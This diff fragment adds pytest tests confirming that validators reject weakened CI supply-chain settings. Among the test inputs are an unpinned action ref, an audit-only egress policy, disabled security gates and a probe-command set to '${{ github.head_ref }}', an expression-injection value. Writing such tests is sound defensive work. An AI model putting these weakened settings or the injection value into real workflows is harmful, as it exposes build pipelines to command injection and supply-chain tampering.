+            "ruff==0.17.6 \\\n    --hash=sha256:" + "0" * 64 + "\n",
+            "missing required package mypy",
+        ),
+    ],
+)
+def test_rejects_hostile_worker_lock(bad_lock: str, expected: str) -> None:
+    dev_text = DEV_LOCK.read_text(encoding="utf-8")
+    errors = validate_worker_lock(bad_lock, dev_text)
+    assert any(expected in err for err in errors), errors
+
+
+@pytest.mark.parametrize(
+    ("target", "replacement", "expected"),
+    [
+        ("@b277b4832b81bd8c89caeb060c529d5f9bcf8ef0 # v1.44.0", "@main", "pin GYST"),
+        (
+            "@b277b4832b81bd8c89caeb060c529d5f9bcf8ef0 # v1.44.0",
+            "@b277b4832b81bd8c89caeb060c529d5f9bcf8ef0",
+            "# vX.Y.Z comment",
+        ),
+        ("egress-policy: block", "egress-policy: audit", "egress-policy must be block"),
+        (
+            "push: ${{ github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v') }}",
+            "push: true",
+            "push input must gate",
+        ),
+        (
+            'probe-command: "/usr/local/bin/python3 -I --version"',
+            'probe-command: "${{ github.head_ref }}"',
+            "expression interpolation",
+        ),
+    ],
+)
+def test_rejects_weakened_container_workflow(target: str, replacement: str, expected: str) -> None:
+    text = WORKFLOW.read_text(encoding="utf-8")
+    assert target in text
+    errors = validate_container_workflow(text.replace(target, replacement, 1))
+    assert any(expected in err for err in errors), errors
+
+
+@pytest.mark.parametrize(
+    "flag",
+    ["hadolint", "require-non-root", "probe-read-only", "trivy", "sign", "sbom", "provenance"],
+)
+def test_rejects_disabled_boolean_security_gates_in_workflow(flag: str) -> None:
+    doc = yaml.safe_load(WORKFLOW.read_text(encoding="utf-8"))
+    doc["jobs"]["worker-base"]["with"][flag] = False
+    mutated = yaml.safe_dump(doc, sort_keys=False)
+    errors = validate_container_workflow(mutated)
+    assert any(f"workflow input {flag} must be true" in err for err in errors), errors
